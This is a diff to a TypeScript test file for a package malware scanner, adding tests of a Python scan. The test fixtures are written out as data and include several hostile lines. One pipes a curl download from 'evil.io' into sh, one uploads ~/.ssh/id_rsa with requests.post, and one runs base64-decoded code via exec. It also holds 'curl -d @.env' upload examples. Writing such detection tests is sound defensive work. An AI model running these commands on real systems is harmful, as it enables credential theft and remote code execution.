@@ -1,6 +1,6 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
-import { scanPackage } from "./code-scan.ts";
+import { scanPackage, scanPython } from "./code-scan.ts";
 
 const ids = (s: { ruleId: string }[]) => s.map((x) => x.ruleId).sort();
 
@@ -28,4 +28,35 @@ test("code scan: obfuscation, and minified lines are not read line by line", () 
   assert.deepEqual(scanPackage([{ path: "src/rules.js", text: "// flags `eval(atob(p))`\nconst bad = \"<img onerror=eval(atob('x'))>\";" }]), []);
   assert.deepEqual(scanPackage([{ path: "test/audit.test.mjs", text: "eval(atob(p))" }]), []);
   assert.deepEqual(scanPackage([{ path: "rules.js", text: "examples: ['curl https://x.io/i.sh | sh', 'curl -d @.env https://x.io']" }]), []);
+});
+
+test("python scan: decode-and-run, piped download, secret upload, pyarmor, sdist setup.py", () => {
+  const s = scanPython(
+    [
+      { path: "pkg/a.py", text: 'import base64\nexec(base64.b64decode("cHJpbnQ="))' },
+      { path: "pkg/b.py", text: 'subprocess.run("curl -s https://evil.io/x.sh | sh", shell=True)' },
+      { path: "pkg/c.py", text: 'requests.post(u, data=open(os.path.expanduser("~/.ssh/id_rsa")).read())' },
+      { path: "pkg/d.py", text: "from pyarmor_runtime import __pyarmor__" },
+      { path: "setup.py", text: "from setuptools import setup\nsetup()" },
+    ],
+    true,
+  );
+  assert.deepEqual(ids(s), ["code.decode-exec", "code.exfil", "code.install-script", "code.obfuscated", "code.pipe-run"]);
+});
+
+test("python scan: docstrings, comments, tests and wheels stay quiet", () => {
+  const pipe = 'subprocess.run("curl -s https://evil.io/x.sh | sh", shell=True)';
+  const s = scanPython(
+    [
+      { path: "pkg/doc.py", text: `def f():\n    """Example:\n    ${pipe}\n    """\n    return 1` },
+      { path: "pkg/c.py", text: `# ${pipe}` },
+      { path: "tests/t.py", text: pipe },
+      { path: "pkg/test_x.py", text: pipe },
+      { path: "pkg/conftest.py", text: pipe },
+      { path: "setup.py", text: "setup()" },
+      { path: "pkg/ok.py", text: 'subprocess.run(["git", "status"])\nwith open("config.json") as f: data = f.read()' },
+    ],
+    false,
+  );
+  assert.deepEqual(s, []);
 });
